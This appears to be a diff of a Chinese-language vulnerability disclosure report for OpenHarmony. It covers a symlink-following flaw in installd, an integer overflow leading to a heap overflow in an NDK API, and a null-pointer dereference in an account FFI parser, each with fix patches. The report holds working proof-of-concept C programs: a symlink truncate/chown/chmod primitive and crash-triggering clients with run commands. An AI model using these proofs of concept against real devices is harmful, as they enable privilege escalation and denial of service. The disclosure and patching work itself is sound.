+        char cwd[200];
+        if (getcwd(cwd, sizeof(cwd)) == NULL) { perror("getcwd"); return 1; }
+        snprintf(target, sizeof(target), "%s/wt_symlink_target.conf", cwd);
+    }
+    snprintf(link, sizeof(link), "%s/payload.txt", dir);
+    snprintf(src, sizeof(src), "%s/payload.src", dir);
+
+    if (mkdir(dir, 0755) != 0 && errno != EEXIST) {
+        perror("mkdir");
+        return 1;
+    }
+    /* 目标文件：模拟受保护的文件 */
+    int fd = open(target, O_CREAT | O_WRONLY | O_TRUNC, 0644);
+    if (fd < 0) { perror("open target"); return 1; }
+    write(fd, "PROTECTED-CONTENT", 17);
+    close(fd);
+
+    /* 攻击者预置的符号链接，指向目标 */
+    unlink(link);
+    if (symlink(target, link) != 0) { perror("symlink"); return 1; }
+
+    /* 待拷贝的源文件 */
+    fd = open(src, O_CREAT | O_WRONLY | O_TRUNC, 0644);
+    if (fd < 0) { perror("open src"); return 1; }
+    write(fd, "X", 1);
+    close(fd);
+
+    printf("--- 前置状态 ---\n");
+    show("target", target);
+    show("dest(symlink)", link);
+
+    /* ① CopyFile：ofstream 语义 = O_WRONLY|O_CREAT|O_TRUNC，跟随链接 */
+    int out = open(link, O_WRONLY | O_CREAT | O_TRUNC, 0644);
+    if (out >= 0) {
+        write(out, "X", 1);
+        close(out);
+    }
+
+    /* ② ChangeFileAttr：chown 按路径，跟随链接。非 root 下 chown 到自身是允许的 */
+    (void)chown(link, getuid(), getgid());
+
+    /* ③ chmod 按路径，跟随链接 */
+    (void)chmod(link, 0666);
+
+    printf("--- 三步之后 ---\n");
+    show("target", target);
+    show("dest(symlink)", link);
+
+    printf("\n如果 target 的内容被截断、mode 变成 0666，说明三步全部作用在链接目标上——\n"
+           "installd 以 root 执行同样序列时，改动的是任意指定的文件。\n");
+    return 0;
 }
-```
-
-三处都在**目的侧**，三处都会跟随符号链接：
-
-- `CopyFile` 用 `std::ofstream out(destinationFile)` 打开，会截断链接指向的目标；
-- `ChangeFileAttr` 内部是 `chown(filePath.c_str(), uid, gid)`；
-- `chmod(destPath.c_str(), mode)` 同理。
-
-而**源侧**有 `PathToRealPath(sourceDir, realPath)` 归一化，**链接分支**有 `AT_SYMLINK_NOFOLLOW`——唯独普通文件的目的侧没有任何防护。
-
-结果：若目的目录中已存在指向目标文件的符号链接，installd 会以 **root** 身份对该目标文件执行截断、改属主、改权限。
-
-**机制演示（2026-12-14，用户态等价复现）**：用与 `CopyDir` 相同的三步系统调用（`open(O_TRUNC)` → `chown` → `chmod`）作用于目的目录中预置的符号链接：
 
 ```
-前置：  target mode=0644 size=17 content="PROTECTED-CONTENT"
-三步后：target mode=0666 size=1  content="X"
-```
 
-目标文件被截断、权限被改——三步全部作用在链接目标上。日志见 `tools/harness/repro/installd/evidence/primitive_demo.log`。
+**PoC 使用方法**：
+依赖与运行参数以本案 PoC 文件注释、README 及验证驱动为准。
 
-**未演示的部分**：installd 本身未被驱动。它是常驻 root 守护进程、经 IPC 接收请求，隔离 harness 无法以同等权限与真实调用链跑通。本条层级为**源码级**。
-
-**这不是孤例。** 同一服务内共梳理出 7 处同型位置：
-
-| 位置 | 形态 |
-|---|---|
-| `CopyDir`（operator L4488/4491/4493） | ofstream 截断 + chown + chmod，全部跟随 |
-| `CopyFile`（operator L2513/2519） | ofstream 打开目的路径并截断 |
-| `ChangeFileAttr`（operator L1868） | chown 按路径 |
-| `UpdateFileProperties`（operator L3967/3971/3975） | access 检查后再 chmod/chown |
-| `ChangeFileStat`（host L3498/3508/3515） | stat 取状态后再 chmod/chown |
-| `ResetSecurityByPath`（host L5471/5477/5482） | access + stat 后 chown |
-| bin 文件分支（host L5298/5305） | access 检查后 chmod |
-
-值得注意的是：同一批文件里**并非没有防护手段**——`O_NOFOLLOW` 用于 L4244、L7554，`fchownat(AT_SYMLINK_NOFOLLOW)` 用于 L4486，`lsetfilecon`（不跟随）用于 `ResetSecurityByPath` 内。说明这是逐个补漏后的遗漏，而非整体设计缺失。
-
-另有一处扫描告警经核为**误报**：`LinkDedupedSo` 处的 `P11_toctou` 使用 `lstat()` 取状态、`rename()` 操作链接本身，两者都不跟随符号链接。
-
-### 3. 触发条件与前提
-
-1. 目的目录中出现攻击者控制的符号链接（目的目录位于应用可写的数据区时成立）；
-2. 该目录随后被 `CopyDir` 作为目的目录使用，且源目录中存在同名普通文件。
-
-两个条件同时满足时，`ofstream` 截断目标 → `chown` 把目标属主改为传入 uid/gid → `chmod` 改权限。
-
-**本次未做端到端确认**：具体可行性取决于调用该拷贝流程的业务路径（数据迁移/恢复）中目的目录的可写性。
+未提供经过独立复跑的完整命令时，报告保留为待补充状态。
 
 ### 4. 影响分析
 
-- **影响模块**：`bundle_framework` 的 installd 服务。
-- **影响功能**：应用数据迁移/恢复时的目录拷贝。
-- **影响版本**（2026-12-15 分支实证，详见 `IMPACT_MATRIX.md`）：v4.1、v5.0、v5.1、v6.0 均在位——四个分支的对应函数已命名为 `CopyFiles`，内部同样是 `if (CopyFile(curPath, innerDesStr)) { ChangeFileAttr(innerDesStr, ...); }`，目的侧无 `lstat`/`O_NOFOLLOW` 防护；master 在位（`CopyDir` L4488-4493）；v7.0 在位（gitcode 镜像，`CopyDir` L3831-3888 目的侧 L3877-3879 的 `CopyFile` / `ChangeFileAttr` / `chmod` 仍为裸路径）。
-- **严重程度**：一旦成立，可将系统文件属主改为应用 uid 并获得写权限，属本地提权。因需预置条件，定 AC:H，综合 7.0（High）。
+**影响的代码模块**：foundation/bundlemanager/bundle_framework
+
+**影响的功能模块**：foundation/bundlemanager/bundle_framework · services/bundlemgr/src/installd
+
+**影响的 OpenHarmony 版本分支**：
+
+**分支判定（严格口径，仅计 branch_evidence）**
+- v4.1: 🔴 affected（符号探测：该分支源码中漏洞函数/形态在位，行号级记录）
+- v5.0: 🔴 affected（符号探测：该分支源码中漏洞函数/形态在位，行号级记录）
+- v5.1: 🔴 affected（符号探测：该分支源码中漏洞函数/形态在位，行号级记录）
+- v6.0: 🔴 affected（符号探测：该分支源码中漏洞函数/形态在位，行号级记录）
+- v7.0: 🔴 affected（符号探测：该分支源码中漏洞函数/形态在位，行号级记录）
+- master: 🔴 affected（源码实证：master 树三侧源码对照，未运行）
+
+（本案例 6 分支：affected 6 = 源码实证 1 + 符号探测 5；not_affected 0；unknown 0）
+
+**上游版本预测（风险线索，不代替分支证据）**
+- [预测] v4.1: ？ 无上游版本信息，无法预测
+- [预测] v5.0: ？ 无上游版本信息，无法预测
+- [预测] v5.1: ？ 无上游版本信息，无法预测
+- [预测] v6.0: ？ 无上游版本信息，无法预测
+- [预测] v7.0: ？ 无上游版本信息，无法预测
+- [预测] master: ？ 无上游版本信息，无法预测
 
 ### 5. 修复建议
 
-目的侧改为不跟随符号链接，本文件内已有先例可循：
+目的侧统一改为不跟随符号链接：拷贝前用 O_NOFOLLOW 打开目的文件（已有 L4244、L7554 的先例可参照），随后对已打开的 fd 调用 fchown/fchmod；或拷贝前用 fstatat(AT_SYMLINK_NOFOLLOW) 拒绝目的路径上的链接。
 
-- L4244、L7554 使用 `open(..., O_NOFOLLOW)`；
-- L4486 使用 `fchownat(..., AT_SYMLINK_NOFOLLOW)`。
+**修复补丁**（`patch.diff`）：
+```diff
+# 修复建议补丁（installd_copydir_dest_symlink）
+# 口径：CopyFile 拷贝前用 lstat 拒绝符号链接目的路径（lstat 不跟随）。
+#       等价修法：改用 open(..., O_NOFOLLOW) + fd 写出；或对已打开的 fd 做 fchown/fchmod。
+# 基线：/d/oh_full 对应检出（见 case.json）
+# 生成：2026-12-15，由原始源文件机械生成
+--- a/foundation/bundlemanager/bundle_framework/services/bundlemgr/src/installd/installd_operator.cpp
++++ b/foundation/bundlemanager/bundle_framework/services/bundlemgr/src/installd/installd_operator.cpp
+@@ -2506,6 +2506,13 @@
+         LOG_E(BMS_TAG_INSTALLD, "Copy file failed due to sourceFile or destinationFile is empty");
+         return false;
+     }
++    // 目的侧不接受符号链接：目的目录位于应用可写区域，攻击者可预置链接指向任意文件，
++    // 后续的 ofstream/chown/chmod 都会跟随它作用到链接目标上（见 CopyDir L4488-4493）。
++    struct stat dstStat = {};
++    if (lstat(destinationFile.c_str(), &dstStat) == 0 && S_ISLNK(dstStat.st_mode)) {
++        LOG_E(BMS_TAG_INSTALLD, "destination file(%{private}s) is a symlink, refuse", destinationFile.c_str());
++        return false;
++    }
+ 
+     std::ifstream in(sourceFile);
+     if (!in.is_open()) {
 
-建议 `CopyFile` 改用 `open(dest, O_CREAT|O_TRUNC|O_WRONLY|O_NOFOLLOW)` 后对 fd 写，`ChangeFileAttr`/`chmod` 改为对已打开的 fd 调 `fchown`/`fchmod`；或在拷贝前用 `fstatat(AT_SYMLINK_NOFOLLOW)` 拒绝目的路径上的链接。
+```
 
 ---
 
@@ -4601,100 +5920,166 @@ if (CopyFile(curPath, destPath)) {              // ① ofstream 打开目的路�
 | 项目 | 值 |
 |---|---|
 | 组件 | foundation/bundlemanager/bundle_framework |
-| 源码文件 | interfaces/kits/native/bundle/src/ability_resource_info.cpp |
-| 关键行号 | `OH_AbilityResourceInfo_Create` 第 144-160 行；分配在 L151，写入在 L157 |
+| 源码文件 | interfaces/kits/native/bundle/src/ability_resource_info.cpp:109-122 |
+| 关键行号 | — |
 | CVE 编号 | （新发现） |
-| CWE 分类 | CWE-190（整数溢出）/ CWE-787（堆越界写） |
-| 严重程度 | Medium（CVSS 3.1 `AV:L/AC:L/PR:L/UI:N/S:U/C:N/I:N/A:H` = 5.5） |
-| 评级依据 | 公开 NDK 接口，尺寸参数完全可控；但执行在调用方自身进程内，影响限于该进程 |
+| CWE 分类 | CWE-190, CWE-787 |
+
+> 源码片段（`interfaces/kits/native/bundle/src/ability_resource_info.cpp:109-122` 关键行号 —，摘自案例目录 `source_snippet.txt`）：
 
 ```c
-OH_NativeBundle_AbilityResourceInfo* OH_AbilityResourceInfo_Create(size_t elementSize)
-{
-    if (elementSize == 0) {                     // 只拦了 0
-        return nullptr;
     }
-    OH_NativeBundle_AbilityResourceInfo* p = static_cast<OH_NativeBundle_AbilityResourceInfo*>(
-        malloc(elementSize * sizeof(OH_NativeBundle_AbilityResourceInfo)));   // 乘积可回绕
-    ...
-    ResetResourceInfo(p, elementSize);          // 按 elementSize 个元素写入
-    return p;
+    return true;
 }
+
+void ResetResourceInfo(OH_NativeBundle_AbilityResourceInfo* resourceInfo, size_t count)
+{
+    if (resourceInfo == nullptr || count == 0) {
+        return;
+    }
+    for (size_t i = 0; i < count; ++i) {
+        resourceInfo[i].appIndex = 0;
+        resourceInfo[i].isDefaultApp = false;
+        resourceInfo[i].bundleName = nullptr;
+        resourceInfo[i].moduleName = nullptr;
+        resourceInfo[i].abilityName = nullptr;
+        resourceInfo[i].label = nullptr;
+        resourceInfo[i].drawableIcon = nullptr;
+    }
+}
+
+bool ReleaseResourceInfo(OH_NativeBundle_AbilityResourceInfo* resourceInfo, size_t count)
+{
+
 ```
 
 ### 2. 漏洞详细描述
 
-`elementSize` 是公开 NDK 接口（`@since 21`）的参数，调用方完全可控，代码只校验了它不等于 0，**没有上界检查**。
+OH_AbilityResourceInfo_Create 用 malloc(elementSize * sizeof(OH_NativeBundle_AbilityResourceInfo)) 分配，随后 ResetResourceInfo(p, elementSize) 按 elementSize 个元素写入。elementSize 是公开 NDK 参数，只对 0 做了校验，无上界检查——乘积在 size_t 上回绕后分配出小于一个元素的缓冲，写入立即越界。
 
-乘积在 `size_t` 上回绕后可能小于一个元素，`malloc` 返回一块远小于所需的内存，而 `ResetResourceInfo` 仍按 `elementSize` 个元素逐项写入——立即越界。
+**触发条件**：调用 OH_AbilityResourceInfo_Create(n)，令 n × sizeof(OH_NativeBundle_AbilityResourceInfo) 在 size_t 上回绕到小于一个元素的值（本环境 sizeof = 48，取 n = 2^64/48 + 1 时乘积为 32）。malloc 成功返回 32 字节，ResetResourceInfo 随即按 48 字节/元素写入。
 
-`ResetResourceInfo` 每个元素写 7 个字段：
-
-```c
-for (size_t i = 0; i < count; ++i) {
-    resourceInfo[i].appIndex = 0;
-    resourceInfo[i].isDefaultApp = false;
-    resourceInfo[i].bundleName = nullptr;   // 以下 5 个指针
-    ...
-}
-```
+**影响路径**：应用进程调用公开 NDK 接口 OH_AbilityResourceInfo_Create(elementSize)（ability_resource_info.cpp:144-157）传入超大 elementSize；L151 malloc(elementSize * sizeof(...)) 发生 size_t 乘法回绕后分配过小缓冲，L157 ResetResourceInfo 按 elementSize 写入导致越界写。仅需普通 NDK 调用能力。
 
 ### 3. PoC 源代码
 
 ```c
-size_t elem = OH_NativeBundle_GetSize();          // 本环境为 48
-size_t count = (SIZE_MAX / elem) + 1;             // 乘积回绕到 32
-OH_NativeBundle_AbilityResourceInfo *p = OH_AbilityResourceInfo_Create(count);
+/* Malformed-input client for OH_AbilityResourceInfo_Create (CWE-190 -> CWE-787).
+ *
+ * Defect, in OH's own source:
+ *   interfaces/kits/native/bundle/src/ability_resource_info.cpp:151-157
+ *     OH_NativeBundle_AbilityResourceInfo* p =
+ *         malloc(elementSize * sizeof(OH_NativeBundle_AbilityResourceInfo));
+ *     ResetResourceInfo(p, elementSize);      // writes elementSize elements
+ *
+ * elementSize is a public NDK parameter guarded only against 0. Pick a value
+ * where the product wraps modulo 2^64 to something smaller than one element and
+ * the allocation succeeds while ResetResourceInfo immediately writes past it.
+ *
+ * Usage: ./poc_resinfo <create|destroy>
+ *   create  : calls OH_AbilityResourceInfo_Create with a wrapping elementSize
+ *   destroy : control — calls it with a normal size (1)
+ *
+ * The element size is obtained from OH_NativeBundle_GetSize(), so no struct
+ * layout is hardcoded here.
+ */
+#include <stdint.h>
+#include <stdio.h>
+#include <stdlib.h>
+#include <string.h>
+
+#include "ability_resource_info.h"
+
+int main(int argc, char **argv)
+{
+    if (argc != 2 || (strcmp(argv[1], "create") && strcmp(argv[1], "destroy"))) {
+        fprintf(stderr, "usage: %s create|destroy\n", argv[0]);
+        return 2;
+    }
+
+    size_t elem = (size_t)OH_NativeBundle_GetSize();
+    if (elem == 0) {
+        fprintf(stderr, "GetSize returned 0\n");
+        return 3;
+    }
+
+    size_t count;
+    if (!strcmp(argv[1], "create")) {
+        /* floor(2^64 / elem) + 1：乘积回绕到不足一个元素 */
+        count = (SIZE_MAX / elem) + 1;
+    } else {
+        count = 1;   /* 对照：正常规模 */
+    }
+
+    printf("case=resinfo_%s elemSize=%zu count=%zu (count*elem mod 2^64 = %zu)\n",
+           argv[1], elem, count, (size_t)(count * elem));
+    fflush(stdout);
+
+    OH_NativeBundle_AbilityResourceInfo *p = OH_AbilityResourceInfo_Create(count);
+    printf("case=resinfo_%s returned %p\n", argv[1], (void *)p);
+    return 0;
+}
+
 ```
 
-完整客户端见 `cases/bundle_ndk_resourceinfo_int_overflow/poc.c`。
+**PoC 使用方法**：
+依赖与运行参数以本案 PoC 文件注释、README 及验证驱动为准。
 
-**运行结果（2026-12-14，重建库 + ASan）**：
-
-```
-create : elemSize=48  count=384307168202282326  (count*elem mod 2^64 = 32)
-         ERROR: AddressSanitizer: heap-buffer-overflow
-         WRITE of size 40 at 0x603000000030（分配区仅 32 字节）
-         run_exit=134
-destroy: elemSize=48  count=1  (count*elem mod 2^64 = 48)
-         returned 0x604000000010，run_exit=0
-```
-
-崩溃点是 `ResetResourceInfo`（被编译器优化为 memset 内联）。对照组用正常尺寸调用，正常返回。
+未提供经过独立复跑的完整命令时，报告保留为待补充状态。
 
 ### 4. 影响分析
 
-- **影响模块**：`bundle_framework` 的 NDK 接口层。
-- **影响功能**：AbilityResourceInfo 的创建。
-- **影响版本**（2026-12-15 分支实证，详见 `IMPACT_MATRIX.md`）：v4.1、v5.0、v5.1、v6.0 均**未引入**——`interfaces/kits/native/bundle/src/ability_resource_info.cpp` 不存在于这些分支（4.1/5.0/5.1/6.0 各自的 `ability_resource_info.cpp` 是另一个文件 `launcher_ability_resource_info.cpp`）；v7.0、master 在位（v7.0 的 `ability_resource_info.cpp` L144-158 `OH_AbilityResourceInfo_Create` 仅校验 `elementSize == 0`、`malloc(elementSize * sizeof(...))` 无上界）。
-- **严重程度**：Medium。接口在调用方自身进程内执行，可致该进程堆破坏与崩溃；不涉及跨进程或提权。
+**影响的代码模块**：foundation/bundlemanager/bundle_framework
+
+**影响的功能模块**：foundation/bundlemanager/bundle_framework · interfaces/kits/native/bundle/src
+
+**影响的 OpenHarmony 版本分支**：
+
+**分支判定（严格口径，仅计 branch_evidence）**
+- v4.1: — not_affected（符号探测：该分支源码无该文件或漏洞符号）
+- v5.0: — not_affected（符号探测：该分支源码无该文件或漏洞符号）
+- v5.1: — not_affected（符号探测：该分支源码无该文件或漏洞符号）
+- v6.0: — not_affected（符号探测：该分支源码无该文件或漏洞符号）
+- v7.0: 🔴 affected（符号探测：该分支源码中漏洞函数/形态在位，行号级记录）
+- master: 🔴 affected（运行实证：验证基线 89882654172b 上运行复现；证据见第 3 节）
+
+（本案例 6 分支：affected 2 = 运行实证 1 + 符号探测 1；not_affected 4；unknown 0）
+
+**上游版本预测（风险线索，不代替分支证据）**
+- [预测] v4.1: ？ 无上游版本信息，无法预测
+- [预测] v5.0: ？ 无上游版本信息，无法预测
+- [预测] v5.1: ？ 无上游版本信息，无法预测
+- [预测] v6.0: ？ 无上游版本信息，无法预测
+- [预测] v7.0: ？ 无上游版本信息，无法预测
+- [预测] master: ？ 无上游版本信息，无法预测
 
 ### 5. 修复建议
 
-```c
-if (elementSize > SIZE_MAX / sizeof(OH_NativeBundle_AbilityResourceInfo)) {
-    APP_LOGE("elementSize too large");
-    return nullptr;
-}
+在 L146 的零值校验之后加上界检查：if (elementSize > SIZE_MAX / sizeof(OH_NativeBundle_AbilityResourceInfo)) { 返回 nullptr 并记录错误 }。或改用 calloc(elementSize, sizeof(T)) 并在返回 nullptr 时统一处理——但 calloc 同样会回绕，仍需显式上界判断。
+
+**修复补丁**（`patch.diff`）：
+```diff
+# 修复建议补丁（bundle_ndk_resourceinfo_int_overflow）
+# 口径：OH_AbilityResourceInfo_Create 在 elementSize == 0 校验之后补上界判断，
+#       取 size_t 溢出临界值；与同目录 native_interface_bundle.cpp 的 MAX_ALLOWED_SIZE 写法同源。
+# 基线：/d/oh_full 对应检出（见 case.json）
+# 生成：2026-12-15，由原始源文件机械生成
+--- a/foundation/bundlemanager/bundle_framework/interfaces/kits/native/bundle/src/ability_resource_info.cpp
++++ b/foundation/bundlemanager/bundle_framework/interfaces/kits/native/bundle/src/ability_resource_info.cpp
+@@ -147,6 +147,11 @@
+         APP_LOGE("failed due to the length of value is 0");
+         return nullptr;
+     }
++    // 上界校验：elementSize * sizeof(...) 会回绕到小于一个元素，导致分配不足而越界写
++    if (elementSize > SIZE_MAX / sizeof(OH_NativeBundle_AbilityResourceInfo)) {
++        APP_LOGE("failed due to the length of value is too large");
++        return nullptr;
++    }
+ 
+     OH_NativeBundle_AbilityResourceInfo* abilityResourceInfo = static_cast<OH_NativeBundle_AbilityResourceInfo *>(
+         malloc(elementSize * sizeof(OH_NativeBundle_AbilityResourceInfo)));
+
 ```
-
-改用 `calloc(elementSize, sizeof(T))` 并不能解决问题——`calloc` 同样会回绕，仍需显式的上界判断。
-
-**补充佐证：这件工具在同一层就有。** 同目录的 `native_interface_bundle.cpp` 第 34 行：
-
-```c
-const size_t MAX_ALLOWED_SIZE = 1024 * 1024;
-```
-
-并在两处分配前都做了校验——`AllocateModuleMetadata`（L395）与 `metadataArray` 分配（L448）：
-
-```c
-if (metadataArraySize > MAX_ALLOWED_SIZE) { ... return false; }
-```
-
-也就是说，**同一组件的同一层已经定义了尺寸上限常量并在别处使用，唯独 `OH_AbilityResourceInfo_Create` 没有采用**。这与本报告第 23 条（bundle bundleName 判空）、第 26 条（installd 符号链接）是同一形态：防护手段现成，个别入口漏用。
-
----
 
 ---
 
@@ -4705,90 +6090,171 @@ if (metadataArraySize > MAX_ALLOWED_SIZE) { ... return false; }
 | 项目 | 值 |
 |---|---|
 | 组件 | base/account/os_account |
-| 源码文件 | frameworks/appaccount/cj/src/appaccount_parameter_parse.cpp |
-| 关键行号 | `SetDataParameters` 第 162-166 行（循环 164，`head->key` 解引用 166） |
+| 源码文件 | frameworks/appaccount/cj/src/appaccount_parameter_parse.cpp:162-166 |
+| 关键行号 | — |
 | CVE 编号 | （新发现） |
-| CWE 分类 | CWE-476（空指针解引用） |
-| 严重程度 | Medium（CVSS 3.1 `AV:L/AC:L/PR:L/UI:N/S:U/C:N/I:N/A:H` = 5.5） |
-| 评级依据 | 本地 CJ FFI 入口，调用方可控的 CArrParameters{head=NULL,size>0} 进入循环后对 head->key 解引用；影响限于调用进程 |
+| CWE 分类 | CWE-476 |
+
+> 源码片段（`frameworks/appaccount/cj/src/appaccount_parameter_parse.cpp:162-166` 关键行号 —，摘自案例目录 `source_snippet.txt`）：
 
 ```c
-void SetDataParameters(CArrParameters parameters, WantParams &wantP)   // appaccount_parameter_parse.cpp:162
+    }
+    return;
+}
+
+void SetDataParameters(CArrParameters parameters, WantParams &wantP)
 {
     for (int i = 0; i < parameters.size; i++) {
-        auto head = parameters.head + i;          // head 本身从未判空
-        if (head->key == nullptr) {               // 第 166 行：head->key 解引用
+        auto head = parameters.head + i;
+        if (head->key == nullptr) {
             continue;
         }
-        ...
+        auto key = std::string(head->key);
+        if (head->valueType == I32_TYPE) { // int32_t
+
 ```
 
 ### 2. 漏洞详细描述
 
-循环边界只取 `parameters.size`，`parameters.head` 未做判空。`CArrParameters` 是 CJ 结构体 `{CParameters *head; int64_t size;}`（`appaccount_defination.h`），两个字段由调用方填充。传 `{head=NULL, size>0}` 时，`parameters.head + i` 得到小地址，随后 `head->key` 解引用即 SIGSEGV。
+SetDataParameters 以 parameters.size 作为循环边界，循环体内 `auto head = parameters.head + i; if (head->key == nullptr)`：parameters.head 本身未判空。CArrParameters 是 CJ 结构体 {CParameters *head; int64_t size;}，两字段由调用方填充；传 {head=NULL, size>0} 时 head + i 得到小地址，head->key 解引用即 SIGSEGV。
 
-**可达性已追通**，两个 `FFI_EXPORT` 入口直接以值收下含 `CArrParameters` 的结构体并透传：
+**触发条件**：调用 FfiAppAccountAppAccountManagerVerifyCredential 或 FfiAppAccountAppAccountManagerSetAuthenticatorProperties，把 options.parameters（或 properties）设为 {head=NULL, size>0}。两个调用方（ParseContextForVerifyCredential / ParseContextForSetAuthenticatorProperties）都只判 `size != 0` 即进入 SetDataParameters —— 这正是进循环的条件。
 
-| FFI 入口（appaccount_ffi.cpp） | 行 | 走向 |
-|---|---|---|
-| `FfiAppAccountAppAccountManagerVerifyCredential(..., CVerifyCredentialOptions cOptions)` | 283/290 | `verifyCredential` → `ParseContextForVerifyCredential` → `SetDataParameters(cOptions.parameters, ...)` |
-| `FfiAppAccountAppAccountManagerSetAuthenticatorProperties(..., CSetPropertiesOptions cOptions)` | 294/300 | `setAuthenticatorProperties` → `ParseContextForSetAuthenticatorProperties` → 两处 `SetDataParameters`（properties / parameters） |
-
-调用方只判了 `size != 0`——正是进入缺陷循环的条件：
-
-```c
-if (cOptions.parameters.size != 0) {
-    SetDataParameters(cOptions.parameters, options.parameters);   // appaccount_impl.cpp:521-523
-}
-```
-
-**与同族的关系**：这是「CJ 数组字段 head 未判空」族在 os_account 组件上的新实例（族内既有 udmf / ipc / kv / hiappevent / i18n / webview / bundle / rdb 等 8 条案例；其后又见 common_event_service，见第 33 条）。
+**影响路径**：应用侧 CJ 代码调用 FfiAppAccountAppAccountManagerVerifyCredential / FfiAppAccountAppAccountManagerSetAuthenticatorProperties（appaccount_ffi.cpp:283 等），把 options.parameters / properties 的 CArrParameters 设为 {head=NULL, size>0}；FFI 透传到 SetDataParameters（appaccount_parameter_parse.cpp:162），按 size 循环访问 head->key，首轮即解引用空指针。
 
 ### 3. PoC 源代码
 
 ```c
-static int32_t ival = 7;
-static CParametersStub one = {0 /* I32_TYPE */, "k", &ival, 0};
-void *head = &one;  long long size = 1;
-if (trigger) { head = NULL; }              // {head=NULL, size=1}
-int rc = set_params(head, size);           // → SetDataParameters → head->key → SIGSEGV
+/* Malformed-input client for the OpenHarmony os_account CJ FFI parameter parse.
+ *
+ * Case: osaccount_cj_setdataparameters_null_head (CWE-476)
+ * Source: base/account/os_account/frameworks/appaccount/cj/src/appaccount_parameter_parse.cpp:162
+ *         void SetDataParameters(CArrParameters parameters, WantParams &wantP)
+ *         {
+ *             for (int i = 0; i < parameters.size; i++) {
+ *                 auto head = parameters.head + i;
+ *                 if (head->key == nullptr) { continue; }   // head never checked
+ *                 ...
+ *         }
+ *
+ * CArrParameters is a CJ struct {CParameters *head; int64_t size;} filled by
+ * the caller. Passing {head=NULL, size>0} makes parameters.head + i a small
+ * address and head->key dereferences it. Reachable from two exported entries:
+ *   FfiAppAccountAppAccountManagerVerifyCredential       -> ParseContextForVerifyCredential
+ *   FfiAppAccountAppAccountManagerSetAuthenticatorProperties -> ParseContextForSetAuthenticatorProperties
+ * whose call sites only test size != 0 before calling SetDataParameters.
+ *
+ * This client dlopens the rebuilt library (the CJ FFI library for os_account
+ * is not produced by this tree's build) and calls the harness shim
+ * wt_set_data_parameters(head, size), which forwards to OH's real
+ * SetDataParameters with a real AAFwk::WantParams.
+ *
+ *   ./poc_osaccount <libappaccount_parse_rt.so> trigger|control|control0
+ *     trigger  : head=NULL, size=1  -> expect SIGSEGV
+ *     control  : valid one-element array -> normal return
+ *     control0 : head=NULL, size=0  -> loop not entered, normal return
+ */
+#define _GNU_SOURCE
+#include <dlfcn.h>
+#include <stdint.h>
+#include <stdio.h>
+#include <string.h>
+
+typedef struct {
+    int8_t valueType;
+    char *key;
+    void *value;
+    int64_t size;
+} CParametersStub;
+
+int main(int argc, char **argv)
+{
+    if (argc != 3) {
+        fprintf(stderr, "usage: %s <lib.so> trigger|control|control0\n", argv[0]);
+        return 2;
+    }
+    void *lib = dlopen(argv[1], RTLD_NOW | RTLD_LOCAL);
+    if (!lib) {
+        fprintf(stderr, "load_error=%s\n", dlerror());
+        return 3;
+    }
+    int (*set_params)(void *, long long) = (int (*)(void *, long long))dlsym(lib, "wt_set_data_parameters");
+    if (!set_params) {
+        fprintf(stderr, "missing wt_set_data_parameters\n");
+        return 4;
+    }
+
+    static int32_t ival = 7;
+    static CParametersStub one = {0 /* I32_TYPE */, "k", &ival, 0};
+    void *head = &one;
+    long long size = 1;
+    if (!strcmp(argv[2], "trigger")) {
+        head = NULL;
+    } else if (!strcmp(argv[2], "control0")) {
+        head = NULL;
+        size = 0;
+    }
+    printf("case=osaccount_setdataparameters_%s head=%s size=%lld\n", argv[2],
+           head ? "valid" : "NULL", size);
+    fflush(stdout);
+
+    int rc = set_params(head, size);
+    printf("case=osaccount_setdataparameters_%s returned=", argv[2]);
+    printf("%d\n", rc);
+    return 0;
+}
+
 ```
 
-完整客户端见 `cases/osaccount_cj_setdataparameters_null_head/poc.c`。
-
-**运行结果（2026-12-15，重建库）**：os_account 的 CJ FFI 库本产品未产出（`out/x86_64_virt` 的 9 个 `libcj_*.so` 里没有它）。用树内 clang + musl sysroot 单独编译 OH 的 `appaccount_parameter_parse.cpp`（未改一行），链接已构建的 `libwant.z.so` / `libutils.z.so`，再加一个 C-linkage shim 供 `poc.c` 调用：
-
-```
-trigger : head=NULL size=1  -> Segmentation fault (core dumped), run_exit=139
-control : head=valid size=1 -> returned=0, run_exit=0
-control0: head=NULL size=0  -> returned=0, run_exit=0
-```
-
-gdb 崩溃 PC 落在 `libappaccount_parse_rt.so` 的代码段内，`addr2line` 定位：
-
-```
-OHOS::AccountSA::SetDataParameters(CArrParameters, OHOS::AAFwk::WantParams&)
-/home/beichen/oh/base/account/os_account/frameworks/appaccount/cj/src/appaccount_parameter_parse.cpp:166
-```
-
-即 `head->key == nullptr` 那一行。证据：`tools/harness/repro/osaccount/evidence/{trigger,control,control0,addr2line}.log`。**层级为「重建库（部分目标）」**。
+**PoC 使用方法**：
+['bash tools/harness/repro/osaccount/build.sh', 'bash tools/harness/repro/osaccount/run.sh trigger   # expect SIGSEGV, run_exit=139', 'bash tools/harness/repro/osaccount/run.sh control   # expect returned=0, run_exit=0', 'bash tools/harness/repro/osaccount/run.sh control0  # head=NULL size=0 -> run_exit=0']
 
 ### 4. 影响分析
 
-- **影响模块**：`base/account/os_account` 的 CJ FFI 层（appaccount）。
-- **影响功能**：`verifyCredential` / `setAuthenticatorProperties` 的 `parameters`（及 `properties`）→ WantParams 转换。
-- **影响版本**（2026-12-16 分支实证，详见 `IMPACT_MATRIX.md`）：v4.1、v5.0 未引入（`frameworks/appaccount` 仅 native，无 cj 目录）；v5.1、v6.0、v7.0、master 在位（`appaccount_parameter_parse.cpp` L162-166 `SetDataParameters` 的 `parameters.head + i` 无 head 判空）。
-- **严重程度**：Medium。接口在调用方自身进程内执行，可致该进程 SIGSEGV；不涉及跨进程或提权。
+**影响的代码模块**：base/account/os_account
+
+**影响的功能模块**：base/account/os_account · frameworks/appaccount/cj/src
+
+**影响的 OpenHarmony 版本分支**：
+
+**分支判定（严格口径，仅计 branch_evidence）**
+- v4.1: — not_affected（符号探测：该分支源码无该文件或漏洞符号）
+- v5.0: — not_affected（符号探测：该分支源码无该文件或漏洞符号）
+- v5.1: 🔴 affected（符号探测：该分支源码中漏洞函数/形态在位，行号级记录）
+- v6.0: 🔴 affected（符号探测：该分支源码中漏洞函数/形态在位，行号级记录）
+- v7.0: 🔴 affected（符号探测：该分支源码中漏洞函数/形态在位，行号级记录）
+- master: 🔴 affected（运行实证：验证基线 a745d97e0e30 上运行复现；证据见第 3 节）
+
+（本案例 6 分支：affected 4 = 运行实证 1 + 符号探测 3；not_affected 2；unknown 0）
+
+**上游版本预测（风险线索，不代替分支证据）**
